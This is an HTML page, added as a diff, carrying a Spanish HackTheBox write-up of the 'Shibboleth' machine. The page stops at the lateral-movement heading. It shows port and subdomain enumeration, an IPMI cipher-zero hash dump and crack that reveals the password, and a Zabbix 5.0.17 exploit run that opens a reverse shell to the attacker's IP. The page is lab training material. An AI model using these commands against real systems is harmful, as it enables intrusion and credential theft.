@@ -1,0 +1,646 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <title>
+  Shibboleth Machine - HackTheBox · Celero0
+</title>
+  <meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="color-scheme" content="light dark">
+
+
+
+
+<meta name="author" content="Celero0">
+<meta name="description" content="Writeup de Shibboleth (HTB, Medium): volcado y crackeo de hash IPMI (cipher zero), RCE autenticado en Zabbix 5.0.17, movimiento lateral por reuso de contraseña y escalada a root explotando CVE-2021-27928 en MariaDB (wsrep_provider).">
+<meta name="keywords" content="ciberseguridad, pentesting, hacking ético, HackTheBox, writeups, redes, eJPT, CWES">
+
+
+
+	<meta name="twitter:card" content="summary">
+	<meta name="twitter:title" content="Shibboleth Machine - HackTheBox">
+	<meta name="twitter:description" content="Writeup de Shibboleth (HTB, Medium): volcado y crackeo de hash IPMI (cipher zero), RCE autenticado en Zabbix 5.0.17, movimiento lateral por reuso de contraseña y escalada a root explotando CVE-2021-27928 en MariaDB (wsrep_provider).">
+
+<meta property="og:url" content="https://celero0.github.io/posts/shibboleth/">
+	<meta property="og:site_name" content="Celero0">
+	<meta property="og:title" content="Shibboleth Machine - HackTheBox">
+	<meta property="og:description" content="Writeup de Shibboleth (HTB, Medium): volcado y crackeo de hash IPMI (cipher zero), RCE autenticado en Zabbix 5.0.17, movimiento lateral por reuso de contraseña y escalada a root explotando CVE-2021-27928 en MariaDB (wsrep_provider).">
+	<meta property="og:locale" content="es">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2026-12-26T20:00:00+00:00">
+		<meta property="article:modified_time" content="2026-12-26T20:00:00+00:00">
+		<meta property="article:tag" content="IPMI">
+		<meta property="article:tag" content="Zabbix">
+		<meta property="article:tag" content="MariaDB">
+		<meta property="article:tag" content="CVE-2021-27928">
+		<meta property="article:tag" content="PasswordReuse">
+		<meta property="article:tag" content="RCE">
+			<meta property="og:see_also" content="https://celero0.github.io/posts/forge/">
+			<meta property="og:see_also" content="https://celero0.github.io/posts/altered/">
+
+
+
+
+<link rel="canonical" href="https://celero0.github.io/posts/shibboleth/">
+
+
+<link rel="preload" href="/fonts/fa-brands-400.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="/fonts/fa-solid-900.woff2" as="font" type="font/woff2" crossorigin>
+
+
+  
+  
+  <link rel="stylesheet" href="/css/coder.min.10964a75b023be9166e685da0b7eb27d2f6e405448ad4674512a801b9873de6d.css" integrity="sha256-EJZKdbAjvpFm5oXaC36yfS9uQFRIrUZ0USqAG5hz3m0=" crossorigin="anonymous" media="screen" />
+
+
+
+
+
+
+  
+    
+    
+    <link rel="stylesheet" href="/css/coder-dark.min.7bae3723f236dac3024e7729da8f0d026ba33c06ce79d59f1f7a1811c81cd52c.css" integrity="sha256-e643I/I22sMCTncp2o8NAmujPAbOedWfH3oYEcgc1Sw=" crossorigin="anonymous" media="screen" />
+  
+
+
+
+ 
+
+
+  
+  
+    
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
+  
+
+
+
+<link rel="icon" type="image/svg+xml" href="/img/favicon.svg" sizes="any">
+<link rel="icon" type="image/png" href="/img/favicon-32x32.png" sizes="32x32">
+<link rel="icon" type="image/png" href="/img/favicon-16x16.png" sizes="16x16">
+
+<link rel="apple-touch-icon" href="/images/apple-touch-icon.png">
+<link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon.png">
+
+<link rel="manifest" href="/site.webmanifest">
+<link rel="mask-icon" href="/images/safari-pinned-tab.svg" color="#5bbad5">
+
+
+
+
+
+
+
+<link rel="preload" href="/fonts/site/atkinson-next.woff2" as="font" type="font/woff2" crossorigin>
+
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","author":{"@type":"Person","name":"Celero0","url":"https://celero0.github.io/"},"dateModified":"2026-12-26T20:00:00Z","datePublished":"2026-12-26T20:00:00Z","description":"Writeup de Shibboleth (HTB, Medium): volcado y crackeo de hash IPMI (cipher zero), RCE autenticado en Zabbix 5.0.17, movimiento lateral por reuso de contraseña y escalada a root explotando CVE-2021-27928 en MariaDB (wsrep_provider).","headline":"Shibboleth Machine - HackTheBox","inLanguage":"es","keywords":"IPMI, Zabbix, MariaDB, CVE-2021-27928, PasswordReuse, RCE","mainEntityOfPage":"https://celero0.github.io/posts/shibboleth/"}</script>
+
+</head>
+
+
+
+
+
+
+<body class="preload-transitions colorscheme-dark">
+  <a class="skip-link" href="#contenido">Saltar al contenido</a>
+
+  <main class="wrapper">
+    <nav class="navigation">
+  <section class="container">
+    
+    <a class="navigation-title" href="https://celero0.github.io/">
+      Celero0
+    </a>
+    
+    
+      <input type="checkbox" id="menu-toggle" />
+      <label class="menu-button float-right" for="menu-toggle">
+        <i class="fa-solid fa-bars fa-fw" aria-hidden="true"></i>
+      </label>
+      <ul class="navigation-list">
+        
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link  is-active" href="/posts/" aria-current="true">Writeups</a>
+            </li>
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link " href="/labs/">Labs</a>
+            </li>
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link " href="/projects/">Proyectos</a>
+            </li>
+          
+            
+            
+            <li class="navigation-item">
+              <a class="navigation-link " href="/about/">About</a>
+            </li>
+          
+        
+        
+        
+          <li class="navigation-item nav-toggle-item">
+            <button id="dark-mode-toggle" class="colorscheme-toggle nav-toggle" type="button" aria-label="Cambiar entre modo claro y oscuro">
+              <i class="fa-solid fa-adjust fa-fw" aria-hidden="true"></i>
+            </button>
+          </li>
+        
+      </ul>
+    
+  </section>
+</nav>
+<span id="contenido" tabindex="-1"></span>
+
+
+    <div class="content">
+      
+  <section class="container post has-toc">
+   <div class="post-layout">
+    <article>
+      <header>
+        <div class="post-title">
+          <h1 class="title">
+            <a class="title-link" href="https://celero0.github.io/posts/shibboleth/">Shibboleth</a>
+          </h1>
+        </div>
+        <div class="post-meta">
+          <div class="date">
+            <span class="posted-on">
+              <i class="fa-solid fa-calendar" aria-hidden="true"></i>
+              <time datetime="2026-12-26T20:00:00Z">
+                26 de diciembre de 2026
+              </time>
+            </span>
+            <span class="reading-time">
+              <i class="fa-solid fa-clock" aria-hidden="true"></i>
+              9 minutos de lectura.
+            </span>
+          </div>
+          
+          
+          <dl class="target-sheet">
+            <div><dt>Sistema</dt><dd>Linux</dd></div>
+            <div><dt>Dificultad</dt><dd><span class="diff diff-medium">Medium</span></dd></div>
+            <div><dt>Tipo</dt><dd>Máquina</dd></div>
+          </dl>
+          
+          
+          
+          
+          <ul class="post-tags" aria-label="Tags">
+            <li><a href="/tags/ipmi/">IPMI</a></li><li><a href="/tags/zabbix/">Zabbix</a></li><li><a href="/tags/mariadb/">MariaDB</a></li><li><a href="/tags/cve-2021-27928/">CVE-2021-27928</a></li><li><a href="/tags/passwordreuse/">PasswordReuse</a></li><li><a href="/tags/rce/">RCE</a></li>
+          </ul>
+          
+        </div>
+      </header>
+
+      <div class="post-content">
+        
+        
+  <details class="toc toc-inline">
+    <summary>Contenido</summary>
+    <nav >
+  <ul>
+    <li><a href="#introducción">Introducción</a></li>
+    <li><a href="#enumeración-nmap">Enumeración Nmap</a></li>
+    <li><a href="#explotando-ipmi">Explotando IPMI</a></li>
+    <li><a href="#enumeración-http">Enumeración HTTP</a></li>
+    <li><a href="#movimiento-lateral">Movimiento lateral</a></li>
+    <li><a href="#escalada-de-privilegios">Escalada de privilegios</a></li>
+    <li><a href="#conclusiones">Conclusiones</a></li>
+  </ul>
+</nav>
+  </details>
+        <h1 id="introducción">
+  Introducción
+  <a class="heading-link" href="#introducci%c3%b3n">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Shibboleth es una máquina Linux de dificultad media cuyo punto de entrada aprovecha una debilidad conocida del protocolo IPMI (cipher zero) para filtrar el hash de un usuario administrador. Tras crackearlo offline, la contraseña obtenida resulta válida en una instancia de Zabbix expuesta en un subdominio, lo que permite explotar una vulnerabilidad de ejecución remota de código autenticada sobre la versión 5.0.17. Desde ahí se logra acceso como el usuario <code>zabbix</code>, y la reutilización de la misma contraseña permite movernos lateralmente hacia la cuenta local <code>ipmi-svc</code>. La escalada final a <code>root</code> se consigue extrayendo credenciales de la configuración de Zabbix y explotando la CVE-2021-27928 en MariaDB, que permite cargar una librería arbitraria como plugin y obtener ejecución de código con los privilegios del proceso de base de datos.</p>
+<h1 id="enumeración-nmap">
+  Enumeración Nmap
+  <a class="heading-link" href="#enumeraci%c3%b3n-nmap">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Se realiza un escaneo de puertos abiertos:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -p- --open -sS --min-rate <span style="color:#a5d6ff">5000</span> -vvv -n -Pn 10.129.105.162 -oG allPorts
+</span></span></code></pre></div><p>El resultado del escaneo revela únicamente el puerto 80/TCP abierto, por lo que realizamos un escaneo de servicio y versiones sobre este puerto:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -p80 -sCV 10.129.105.162 -oN portServices
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Starting Nmap 7.991 <span style="color:#ff7b72;font-weight:bold">(</span> https://nmap.org <span style="color:#ff7b72;font-weight:bold">)</span> at 2026-12-26 18:41 -0500
+</span></span><span style="display:flex;"><span>Stats: 0:00:06 elapsed; <span style="color:#a5d6ff">0</span> hosts completed <span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">1</span> up<span style="color:#ff7b72;font-weight:bold">)</span>, <span style="color:#a5d6ff">1</span> undergoing Service Scan
+</span></span><span style="display:flex;"><span>Service scan Timing: About 0.00% <span style="color:#ff7b72">done</span>
+</span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#ff7b72">for</span> 10.129.105.162
+</span></span><span style="display:flex;"><span>Host is up <span style="color:#ff7b72;font-weight:bold">(</span>0.15s latency<span style="color:#ff7b72;font-weight:bold">)</span>.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.41
+</span></span><span style="display:flex;"><span>|_http-title: Did not follow redirect to http://shibboleth.htb/
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.41 <span style="color:#ff7b72;font-weight:bold">(</span>Ubuntu<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>Service Info: Host: shibboleth.htb
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span style="display:flex;"><span>Nmap <span style="color:#ff7b72">done</span>: <span style="color:#a5d6ff">1</span> IP address <span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">1</span> host up<span style="color:#ff7b72;font-weight:bold">)</span> scanned in 10.63 seconds
+</span></span></code></pre></div><p>Del resultado obtenemos el servicio que corre detrás del puerto; además encontramos el nombre de dominio <code>shibboleth.htb</code>, por lo que lo agregamos a nuestro <code>/etc/hosts</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/hosts | tail -n <span style="color:#a5d6ff">1</span>
+</span></span><span style="display:flex;"><span>10.129.105.162  shibboleth.htb
+</span></span></code></pre></div><p>Ahora realizamos una búsqueda de subdominios con el siguiente comando:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://shibboleth.htb/ -H <span style="color:#a5d6ff">&#34;Host: FUZZ.shibboleth.htb&#34;</span> -fw <span style="color:#a5d6ff">18</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>________________________________________________
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span> :: Method           : GET
+</span></span><span style="display:flex;"><span> :: URL              : http://shibboleth.htb/
+</span></span><span style="display:flex;"><span> :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+</span></span><span style="display:flex;"><span> :: Header           : Host: FUZZ.shibboleth.htb
+</span></span><span style="display:flex;"><span> :: Follow redirects : false
+</span></span><span style="display:flex;"><span> :: Calibration      : false
+</span></span><span style="display:flex;"><span> :: Timeout          : <span style="color:#a5d6ff">10</span>
+</span></span><span style="display:flex;"><span> :: Threads          : <span style="color:#a5d6ff">40</span>
+</span></span><span style="display:flex;"><span> :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+</span></span><span style="display:flex;"><span> :: Filter           : Response words: <span style="color:#a5d6ff">18</span>
+</span></span><span style="display:flex;"><span>________________________________________________
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>zabbix                  <span style="color:#ff7b72;font-weight:bold">[</span>Status: 200, Size: 3686, Words: 192, Lines: 30, Duration: 159ms<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span><span style="display:flex;"><span>monitor                 <span style="color:#ff7b72;font-weight:bold">[</span>Status: 200, Size: 3686, Words: 192, Lines: 30, Duration: 156ms<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span><span style="display:flex;"><span>monitoring              <span style="color:#ff7b72;font-weight:bold">[</span>Status: 200, Size: 3686, Words: 192, Lines: 30, Duration: 160ms<span style="color:#ff7b72;font-weight:bold">]</span>
+</span></span></code></pre></div><p>Encontramos los subdominios <code>zabbix</code>, <code>monitor</code> y <code>monitoring</code>, por lo que los agregamos a nuestro <code>/etc/hosts</code>.</p>
+<p>Antes de continuar con la enumeración HTTP, realizamos un escaneo de Nmap para revisar los puertos UDP:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sU --top-ports <span style="color:#a5d6ff">100</span> --max-retries <span style="color:#a5d6ff">2</span> -T4 10.129.105.162 -oN udpPorts
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Starting Nmap 7.991 <span style="color:#ff7b72;font-weight:bold">(</span> https://nmap.org <span style="color:#ff7b72;font-weight:bold">)</span> at 2026-12-26 18:53 -0500
+</span></span><span style="display:flex;"><span>Warning: 10.129.105.162 giving up on port because retransmission cap hit <span style="color:#ff7b72;font-weight:bold">(</span>2<span style="color:#ff7b72;font-weight:bold">)</span>.
+</span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#ff7b72">for</span> shibboleth.htb <span style="color:#ff7b72;font-weight:bold">(</span>10.129.105.162<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>Host is up <span style="color:#ff7b72;font-weight:bold">(</span>0.15s latency<span style="color:#ff7b72;font-weight:bold">)</span>.
+</span></span><span style="display:flex;"><span>Not shown: <span style="color:#a5d6ff">84</span> open|filtered udp ports <span style="color:#ff7b72;font-weight:bold">(</span>no-response<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>PORT      STATE  SERVICE
+</span></span><span style="display:flex;"><span>88/udp    closed kerberos-sec
+</span></span><span style="display:flex;"><span>111/udp   closed rpcbind
+</span></span><span style="display:flex;"><span>138/udp   closed netbios-dgm
+</span></span><span style="display:flex;"><span>158/udp   closed pcmail-srv
+</span></span><span style="display:flex;"><span>443/udp   closed https
+</span></span><span style="display:flex;"><span>623/udp   open   asf-rmcp
+</span></span><span style="display:flex;"><span>1030/udp  closed iad1
+</span></span><span style="display:flex;"><span>1434/udp  closed ms-sql-m
+</span></span><span style="display:flex;"><span>1645/udp  closed radius
+</span></span><span style="display:flex;"><span>2048/udp  closed dls-monitor
+</span></span><span style="display:flex;"><span>3283/udp  closed netassistant
+</span></span><span style="display:flex;"><span>4500/udp  closed nat-t-ike
+</span></span><span style="display:flex;"><span>32768/udp closed omad
+</span></span><span style="display:flex;"><span>49153/udp closed unknown
+</span></span><span style="display:flex;"><span>49186/udp closed unknown
+</span></span><span style="display:flex;"><span>49188/udp closed unknown
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Nmap <span style="color:#ff7b72">done</span>: <span style="color:#a5d6ff">1</span> IP address <span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">1</span> host up<span style="color:#ff7b72;font-weight:bold">)</span> scanned in 10.72 seconds
+</span></span></code></pre></div><h1 id="explotando-ipmi">
+  Explotando IPMI
+  <a class="heading-link" href="#explotando-ipmi">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Encontramos el puerto 623/UDP abierto, correspondiente al servicio IPMI (Intelligent Platform Management Interface).</p>
+<p>IPMI es un estándar que permite administrar y monitorear servidores de forma remota, independientemente del sistema operativo o de si están encendidos. Permite realizar tareas como encender, apagar y reiniciar equipos, gestionar su arranque, recuperarlos ante fallos y supervisar componentes de hardware como temperaturas, voltajes y ventiladores.</p>
+<p>Para más información sobre cómo explotar este servicio, se puede consultar el siguiente enlace de HackTricks: <a href="https://hacktricks.wiki/es/network-services-pentesting/623-udp-ipmi.html#descripci%C3%B3n-general-de-ipmi"  class="external-link" target="_blank" rel="noopener">https://hacktricks.wiki/es/network-services-pentesting/623-udp-ipmi.html#descripci%C3%B3n-general-de-ipmi</a></p>
+<p>Podemos identificar la versión de IPMI con el siguiente comando de Nmap:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sU --script ipmi-version -p <span style="color:#a5d6ff">623</span> 10.129.105.162
+</span></span><span style="display:flex;"><span>Starting Nmap 7.991 <span style="color:#ff7b72;font-weight:bold">(</span> https://nmap.org <span style="color:#ff7b72;font-weight:bold">)</span> at 2026-12-26 18:56 -0500
+</span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#ff7b72">for</span> shibboleth.htb <span style="color:#ff7b72;font-weight:bold">(</span>10.129.105.162<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>Host is up <span style="color:#ff7b72;font-weight:bold">(</span>0.15s latency<span style="color:#ff7b72;font-weight:bold">)</span>.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT    STATE SERVICE
+</span></span><span style="display:flex;"><span>623/udp open  asf-rmcp
+</span></span><span style="display:flex;"><span>| ipmi-version: 
+</span></span><span style="display:flex;"><span>|   Version: 
+</span></span><span style="display:flex;"><span>|     IPMI-2.0
+</span></span><span style="display:flex;"><span>|   UserAuth: password, md5, md2, null
+</span></span><span style="display:flex;"><span>|   PassAuth: auth_msg, auth_user, non_null_user
+</span></span><span style="display:flex;"><span>|_  Level: 1.5, 2.0
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Nmap <span style="color:#ff7b72">done</span>: <span style="color:#a5d6ff">1</span> IP address <span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">1</span> host up<span style="color:#ff7b72;font-weight:bold">)</span> scanned in 0.64 seconds
+</span></span></code></pre></div><p>Este servicio tiene una vulnerabilidad conocida como &ldquo;cipher zero&rdquo;, que permite obtener el hash de un usuario sin autenticación previa. Para comprobar si el servicio es vulnerable, podemos usar el siguiente módulo de Metasploit:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>msfconsole
+</span></span><span style="display:flex;"><span>use auxiliary/scanner/ipmi/ipmi_cipher_zero
+</span></span><span style="display:flex;"><span>set RHOSTS 10.129.105.162
+</span></span><span style="display:flex;"><span>run
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>*<span style="color:#ff7b72;font-weight:bold">]</span> Sending IPMI requests to 10.129.105.162-&gt;10.129.105.162 <span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">1</span> hosts<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> 10.129.105.162:623 - IPMI - VULNERABLE: Accepted a session open request <span style="color:#ff7b72">for</span> cipher zero
+</span></span></code></pre></div><p>Confirmamos que el servicio es vulnerable. Para explotarlo utilizamos el siguiente módulo:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>use auxiliary/scanner/ipmi/ipmi_dumphashes
+</span></span><span style="display:flex;"><span>set RHOSTS 10.129.105.162
+</span></span><span style="display:flex;"><span>run
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> 10.129.105.162:623 - IPMI - Hash found: Administrator:ef40f6e60202000037060d0e8ac6576cc449c70a38b211f83fb4815b868ec98563bc4f8c558b7fc7a123456789abcdefa123456789abcdef140d41646d696e6973747261746f72:c8add6e75a8b75d5e2d6423867739dae81d5fd6e
+</span></span></code></pre></div><p>Obtenemos el hash del usuario <code>Administrator</code>, lo guardamos en un archivo llamado <code>hash.txt</code> y lo crackeamos con <code>hashcat</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat hash.txt  
+</span></span><span style="display:flex;"><span>ef40f6e60202000037060d0e8ac6576cc449c70a38b211f83fb4815b868ec98563bc4f8c558b7fc7a123456789abcdefa123456789abcdef140d41646d696e6973747261746f72:c8add6e75a8b75d5e2d6423867739dae81d5fd6e
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>hashcat -m <span style="color:#a5d6ff">7300</span> hash.txt /usr/share/wordlists/rockyou.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Watchdog: Hardware monitoring interface not found on your system.
+</span></span><span style="display:flex;"><span>Watchdog: Temperature abort trigger disabled.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Host memory allocated <span style="color:#ff7b72">for</span> this attack: <span style="color:#a5d6ff">514</span> MB <span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">10467</span> MB free<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ef40f6e60202000037060d0e8ac6576cc449c70a38b211f83fb4815b868ec98563bc4f8c558b7fc7a123456789abcdefa123456789abcdef140d41646d696e6973747261746f72:c8add6e75a8b75d5e2d6423867739dae81d5fd6e:ilovepumkinpie1
+</span></span></code></pre></div><p>Encontramos que la contraseña de <code>Administrator</code> es <code>ilovepumkinpie1</code>.</p>
+<h1 id="enumeración-http">
+  Enumeración HTTP
+  <a class="heading-link" href="#enumeraci%c3%b3n-http">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
+  </a>
+</h1>
+<p>Al entrar al dominio principal, nos encontramos con la siguiente página, que no presenta ninguna funcionalidad relevante para investigar:</p>
+<img alt="Captura de Shibboleth Machine: Enumeración HTTP" width="1723" height="860" decoding="async" src="/images/Pasted image 20261226221239.png">
+<p>Inspeccionando el subdominio <code>zabbix.shibboleth.htb</code>, encontramos que está corriendo Zabbix, una plataforma de monitorización distribuida y de código abierto, pensada para vigilar en tiempo real el estado y rendimiento de redes, servidores, máquinas virtuales, bases de datos, aplicaciones y servicios en la nube.</p>
+<p>Nos encontramos con un formulario de login, por lo que probamos las credenciales obtenidas mediante la explotación de IPMI:</p>
+<img alt="Captura de Shibboleth Machine: Enumeración HTTP" width="1162" height="646" loading="lazy" decoding="async" src="/images/Pasted image 20261226221505.png">
+<p>Las credenciales son válidas, por lo que accedemos al dashboard, donde identificamos la versión <code>Zabbix 5.0.17</code>. Al realizar una búsqueda con <code>searchsploit</code>, encontramos el siguiente exploit:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>searchsploit zabbix 5.0.17
+</span></span><span style="display:flex;"><span>---------------------------------------------------------
+</span></span><span style="display:flex;"><span>Zabbix 5.0.17 - Authenticated Remote Code Execution <span style="color:#ff7b72;font-weight:bold">(</span>RCE<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span><span style="display:flex;"><span>---------------------------------------------------------
+</span></span><span style="display:flex;"><span>php/webapps/50816.py
+</span></span><span style="display:flex;"><span>---------------------------------------------------------
+</span></span></code></pre></div><p>Descargamos el exploit con el siguiente comando:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>searchsploit -m php/webapps/50816.py
+</span></span></code></pre></div><p>Nos ponemos en escucha por el puerto 2222 con <code>penelope</code>, y posteriormente ejecutamos el script de la siguiente forma:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 50816.py http://zabbix.shibboleth.htb Administrator ilovepumkinpie1 10.10.14.187 <span style="color:#a5d6ff">2222</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>*<span style="color:#ff7b72;font-weight:bold">]</span> this exploit is tested against Zabbix 5.0.17 only
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>*<span style="color:#ff7b72;font-weight:bold">]</span> can reach the author @ https://hussienmisbah.github.io/
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> the payload has been Uploaded Successfully
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> you should find it at http://zabbix.shibboleth.htb/items.php?form<span style="color:#ff7b72;font-weight:bold">=</span>update&amp;<span style="color:#79c0ff">hostid</span><span style="color:#ff7b72;font-weight:bold">=</span>10084&amp;<span style="color:#79c0ff">itemid</span><span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">33617</span>
+</span></span><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">[</span>+<span style="color:#ff7b72;font-weight:bold">]</span> set the listener at <span style="color:#a5d6ff">2222</span> please...
+</span></span></code></pre></div><p>Obtenemos una consola interactiva como el usuario <code>zabbix</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>zabbix@shibboleth:/$ id
+</span></span><span style="display:flex;"><span><span style="color:#79c0ff">uid</span><span style="color:#ff7b72;font-weight:bold">=</span>110<span style="color:#ff7b72;font-weight:bold">(</span>zabbix<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#79c0ff">gid</span><span style="color:#ff7b72;font-weight:bold">=</span>118<span style="color:#ff7b72;font-weight:bold">(</span>zabbix<span style="color:#ff7b72;font-weight:bold">)</span> <span style="color:#79c0ff">groups</span><span style="color:#ff7b72;font-weight:bold">=</span>118<span style="color:#ff7b72;font-weight:bold">(</span>zabbix<span style="color:#ff7b72;font-weight:bold">)</span>
+</span></span></code></pre></div><h1 id="movimiento-lateral">
+  Movimiento lateral
+  <a class="heading-link" href="#movimiento-lateral">
+    <i class="fa-solid fa-link" aria-hidden="true" title="Link to heading"></i>
+    <span class="sr-only">Link to heading</span>
